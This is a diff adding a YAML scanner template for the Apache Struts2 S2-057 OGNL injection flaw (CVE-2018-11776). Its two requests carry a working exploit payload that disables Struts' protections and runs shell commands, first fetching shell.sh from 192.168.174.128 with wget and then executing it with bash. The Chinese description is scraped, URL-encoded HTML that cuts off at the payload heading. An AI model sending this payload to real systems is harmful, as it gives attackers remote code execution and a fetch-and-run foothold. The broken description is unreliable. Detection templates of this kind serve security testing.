@@ -1,0 +1,136 @@
+Id:
+VulnIde: 'vuln-Tss-19049'
+Name: 'Apache Struts2 S2-057 远程代码执行漏洞 CVE-2018-11776'
+CVEId: 'CVE-2018-11776'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/struts2-showcase/$%7B(%23dm%3D%40ognl.OgnlContext%40DEFAULT_MEMBER_ACCESS).(%23ct%3D%23request%5B%27struts.valueStack%27%5D.context).(%23cr%3D%23ct%5B%27com.opensymphony.xwork2.ActionContext.container%27%5D).(%23ou%3D%23cr.getInstance(%40com.opensymphony.xwork2.ognl.OgnlUtil%40class)).(%23ou.getExcludedPackageNames().clear()).(%23ou.getExcludedClasses().clear()).(%23ct.setMemberAccess(%23dm)).(%23a%3D%40java.lang.Runtime%40getRuntime().exec(%27wget%20192.168.174.128/shell.sh%27)).(%40org.apache.commons.io.IOUtils%40toString(%23a.getInputStream()))%7D/actionChain1.action'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    PostData: |-
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+  - Method: GET
+    Url: '/struts2-showcase/$%7B(%23dm%3D%40ognl.OgnlContext%40DEFAULT_MEMBER_ACCESS).(%23ct%3D%23request%5B%27struts.valueStack%27%5D.context).(%23cr%3D%23ct%5B%27com.opensymphony.xwork2.ActionContext.container%27%5D).(%23ou%3D%23cr.getInstance(%40com.opensymphony.xwork2.ognl.OgnlUtil%40class)).(%23ou.getExcludedPackageNames().clear()).(%23ou.getExcludedClasses().clear()).(%23ct.setMemberAccess(%23dm)).(%23a%3D%40java.lang.Runtime%40getRuntime().exec(%27bash%20shell.sh%27)).(%40org.apache.commons.io.IOUtils%40toString(%23a.getInputStream()))%7D/actionChain1.action'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    PostData: |-
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】Apache Struts2 S2-057 远程代码执行漏洞 CVE-2018-11776
+  
+  【复现要点（语料节选）】
+  %3Ch1%3EApache Struts2 S2-057 远程代码执行漏洞 CVE-2018-11776%3C/h1%3E
+  %3Ch2%3E漏洞描述%3C/h2%3E
+  %3Cp%3E漏洞详情：%3C/p%3E
+  %3Cul%3E
+  %3Cli%3E%3Ca href="https://cwiki.apache.org/confluence/display/WW/S2-057"%3Ehttps://cwiki.apache.org/confluence/display/WW/S2-057%3C/a%3E%3C/li%3E
+  %3Cli%3E%3Ca href="https://lgtm.com/blog/apache_struts_CVE-2018-11776"%3Ehttps://lgtm.com/blog/apache_struts_CVE-2018-11776%3C/a%3E%3C/li%3E
+  %3Cli%3E%3Ca href="https://xz.aliyun.com/t/2618"%3Ehttps://xz.aliyun.com/t/2618%3C/a%3E%3C/li%3E
+  %3Cli%3E%3Ca href="https://mp.weixin.qq.com/s/iBLrrXHvs7agPywVW7TZrg"%3Ehttps://mp.weixin.qq.com/s/iBLrrXHvs7agPywVW7TZrg%3C/a%3E%3C/li%3E
+  %3C/ul%3E
+  %3Ch2%3E漏洞影响%3C/h2%3E
+  %3Cp%3E影响版本：Struts <= 2.3.34、Struts 2.5.16%3C/p%3E
+  %3Ch2%3E环境搭建%3C/h2%3E
+  %3Cp%3EVulhub 执行以下命令启动 s2-057 测试环境：%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Edocker-compose build
+  docker-compose up -d
+  %3C/pre%3E
+  %3Cp%3E启动环境后，访问 http://your-ip:8080/orders.xhtml 即可看到 showcase 页面。%3C/p%3E
+  %3Ch2%3E漏洞复现%3C/h2%3E
+  %3Cp%3ES2-057 需要以下条件：%3C/p%3E
+  %3Cul%3E
+  %3Cli%3EalwaysSelectFullNamespace 为真%3C/li%3E
+  %3Cli%3E操作元素没有设置命名空间属性，或者使用通配符%3C/li%3E
+  %3C/ul%3E
+  %3Cp%3E命名空间会被用户从 uri 传递过来，解析为 OGNL 表达式，最终导致远程代码执行漏洞。%3C/p%3E
+  %3Cp%3E有效载荷：%3C/p%3E
+  %3C
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-49036）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=149036
+  https://cwiki.apache.org/confluence/display/WW/S2-057
+  https://cwiki.apache.org/confluence/display/WW/S2-057%3C/a%3E%3C/li%3E
+  https://xz.aliyun.com/t/2618
+PocType: yaml
+PocNum: 2
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Apache Struts2 S2-057 远程代码执行漏洞 CVE-2018-11776
+    Description: |
+      【语料描述】Apache Struts2 S2-057 远程代码执行漏洞 CVE-2018-11776
+      
+      【复现要点（语料节选）】
+      %3Ch1%3EApache Struts2 S2-057 远程代码执行漏洞 CVE-2018-11776%3C/h1%3E
+      %3Ch2%3E漏洞描述%3C/h2%3E
+      %3Cp%3E漏洞详情：%3C/p%3E
+      %3Cul%3E
+      %3Cli%3E%3Ca href="https://cwiki.apache.org/confluence/display/WW/S2-057"%3Ehttps://cwiki.apache.org/confluence/display/WW/S2-057%3C/a%3E%3C/li%3E
+      %3Cli%3E%3Ca href="https://lgtm.com/blog/apache_struts_CVE-2018-11776"%3Ehttps://lgtm.com/blog/apache_struts_CVE-2018-11776%3C/a%3E%3C/li%3E
+      %3Cli%3E%3Ca href="https://xz.aliyun.com/t/2618"%3Ehttps://xz.aliyun.com/t/2618%3C/a%3E%3C/li%3E
+      %3Cli%3E%3Ca href="https://mp.weixin.qq.com/s/iBLrrXHvs7agPywVW7TZrg"%3Ehttps://mp.weixin.qq.com/s/iBLrrXHvs7agPywVW7TZrg%3C/a%3E%3C/li%3E
+      %3C/ul%3E
+      %3Ch2%3E漏洞影响%3C/h2%3E
+      %3Cp%3E影响版本：Struts <= 2.3.34、Struts 2.5.16%3C/p%3E
+      %3Ch2%3E环境搭建%3C/h2%3E
+      %3Cp%3EVulhub 执行以下命令启动 s2-057 测试环境：%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Edocker-compose build
+      docker-compose up -d
+      %3C/pre%3E
+      %3Cp%3E启动环境后，访问 http://your-ip:8080/orders.xhtml 即可看到 showcase 页面。%3C/p%3E
+      %3Ch2%3E漏洞复现%3C/h2%3E
+      %3Cp%3ES2-057 需要以下条件：%3C/p%3E
+      %3Cul%3E
+      %3Cli%3EalwaysSelectFullNamespace 为真%3C/li%3E
+      %3Cli%3E操作元素没有设置命名空间属性，或者使用通配符%3C/li%3E
+      %3C/ul%3E
+      %3Cp%3E命名空间会被用户从 uri 传递过来，解析为 OGNL 表达式，最终导致远程代码执行漏洞。%3C/p%3E
+      %3Cp%3E有效载荷：%3C/p%3E
+      %3C
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-49036）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-49036)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-49036). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
